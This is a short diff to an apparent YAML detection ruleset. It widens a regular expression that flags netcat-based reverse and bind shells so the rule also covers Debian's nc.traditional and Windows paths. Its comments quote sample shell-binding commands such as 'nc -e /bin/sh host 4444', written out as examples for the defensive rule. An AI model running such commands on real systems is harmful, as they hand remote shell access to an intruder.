@@ -773,7 +773,8 @@ rules:
       # interpreter bound to the socket (`nc -e /bin/sh host 4444`,
       # `ncat host 4444 -e /bin/bash`). -e/-c only count when a shell or
       # interpreter follows, since BSD/macOS nc reuse -c for CRLF.
-      - '(?:^|[\s;&|(`])(?:\S*/)?(?:nc|ncat|netcat)(?:\.exe)?(?=\s)[^\n;&|]*?\s(?:-[a-z]*[ec]\s*["'']?(?:\S*[/\\])?(?:(?:ba|z|da|k|c|tc|fi|a)?sh|python[\d.]*|perl|ruby|php|node|cmd|powershell|pwsh)(?:\.exe)?(?=["''\s;&|)]|$)|--(?:sh-|lua-)?exec\b)'
+      # nc.traditional is Debian's -e capable build; C:\tools\nc.exe a Windows path.
+      - '(?:^|[\s;&|(`])(?:\S*[/\\])?(?:nc|ncat|netcat)(?:\.exe|\.traditional)?(?=\s)[^\n;&|]*?\s(?:-[a-z]*[ec]\s*["'']?(?:\S*[/\\])?(?:(?:ba|z|da|k|c|tc|fi|a)?sh|python[\d.]*|perl|ruby|php|node|cmd|powershell|pwsh)(?:\.exe)?(?=["''\s;&|)]|$)|--(?:sh-|lua-)?exec\b)'
       # A bare `import os` is not RCE — `python -c "import os; print(os.getcwd())"`
       # and reading `os.environ[...]` are routine, benign introspection. Flag the
       # actual execution sinks instead: exec()/eval() calls, os.system/os.popen/
